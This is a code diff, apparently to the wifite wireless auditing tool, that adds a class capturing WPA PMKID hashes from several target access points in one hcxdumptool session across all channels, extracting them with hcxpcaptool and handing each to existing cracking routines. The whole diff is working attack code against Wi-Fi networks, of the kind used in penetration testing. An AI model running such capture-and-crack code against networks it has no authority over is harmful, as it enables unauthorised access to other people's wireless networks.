@@ -931,3 +931,129 @@ class AttackPMKID(Attack):
         pmkid_file = self._generate_pmkid_filepath('.cap')
         copy(pmkid_hash, pmkid_file)
         return pmkid_file
+
+
+class AttackPMKIDAll(object):
+    '''
+        Captures PMKID hashes for all given targets at once,
+        using a single hcxdumptool process that hops across all
+        available frequencies (-F). Hashes are re-filtered by BSSID.
+    '''
+
+    def __init__(self, targets):
+        self.targets = targets
+        self.pcapng_file = Configuration.temp('pmkid-all.pcapng')
+        self.hashes = {}  # Map of BSSID (lowercase, no colons) -> pmkid hash line
+
+    def run(self):
+        '''
+            Captures PMKID for all targets concurrently,
+            then saves and cracks each captured hash.
+            Returns: dict of BSSID (no colons) -> pmkid hash (str)
+        '''
+        from ..util.process import Process
+
+        # Check that we have all required tools
+        dependencies = [
+            'hcxdumptool',
+            'hcxpcaptool',
+        ]
+        missing_deps = [dep for dep in dependencies if not Process.exists(dep)]
+        if len(missing_deps) > 0:
+            Color.pl('{!} Skipping PMKID capture, missing required tools: {O}%s{W}' % ', '.join(missing_deps))
+            return {}
+
+        Color.pl('\n{+} Capturing PMKID for {C}%d{W} target(s) at once...' % len(self.targets))
+
+        if os.path.exists(self.pcapng_file):
+            os.remove(self.pcapng_file)
+
+        # Start a single hcxdumptool process capturing on all available
+        # frequencies (-F), since targets may be on different channels.
+        # Note: hcxdumptool does not filter by BSSID (it records anything it
+        # finds), so hashes are re-filtered by BSSID after extraction.
+        command = [
+            'hcxdumptool',
+            '-i', Configuration.interface,
+            '-w', self.pcapng_file,
+            '-F'
+        ]
+        dumptool = Process(command, devnull=True)
+
+        try:
+            timer = Timer(Configuration.pmkid_timeout)
+            while timer.remaining() > 0:
+                time.sleep(2)
+                self._extract_hashes()
+                if len(self.hashes) >= len(self.targets):
+                    break  # Captured all targets
+        finally:
+            dumptool.interrupt()
+
+        self._extract_hashes()
+
+        # Save & crack each captured hash
+        for target in self.targets:
+            bssid = target.bssid.lower().replace(':', '')
+            pmkid_hash = self.hashes.get(bssid)
+            if pmkid_hash is None:
+                Color.pl('{!} {O}No PMKID captured for {C}%s{W}' % (target.essid or target.bssid))
+                continue
+
+            Color.pl('{+} {C}Captured PMKID{W} for {G}%s{W} ({C}%s{W})' % (
+                target.essid or target.bssid, target.bssid))
+
+            # Reuse AttackPMKID's save/crack logic
+            attack = AttackPMKID(target)
+            pmkid_file = attack.save_pmkid(pmkid_hash)
+            attack.crack_pmkid_file(pmkid_file)
+            if attack.crack_result:
+                attack.crack_result.save()
+
+        return self.hashes
+
+    @staticmethod
+    def parse_hash_lines(output):
+        '''
+            Parses hcxpcaptool output (one hash per line, format
+            'hash*bssid*station*essid') into a dict of
+            BSSID (lowercase, no colons) -> hash line.
+            Duplicate BSSIDs are ignored (first occurrence wins).
+        '''
+        hashes = {}
+        for line in output.split('\n'):
+            line = line.strip()
+            if not line:
+                continue
+            fields = line.split('*')
+            if len(fields) >= 3:
+                bssid = fields[1].lower().replace(':', '')
+                if bssid not in hashes:
+                    hashes[bssid] = line
+        return hashes
+
+    def _extract_hashes(self):
+        '''Extracts PMKID hashes from the pcapng; populates self.hashes'''
+        from ..util.process import Process
+
+        output_file = Configuration.temp('pmkid-all.22000')
+        if os.path.exists(output_file):
+            os.remove(output_file)
+
+        command = [
+            'hcxpcaptool',
+            '-z', output_file,
+            self.pcapng_file
+        ]
+        Process(command, devnull=True).wait()
+
+        self.hashes = {}
+        if not os.path.exists(output_file):
+            return
+
+        with open(output_file, 'r') as f:
+            output = f.read()
+
+        os.remove(output_file)
+
+        self.hashes = self.parse_hash_lines(output)
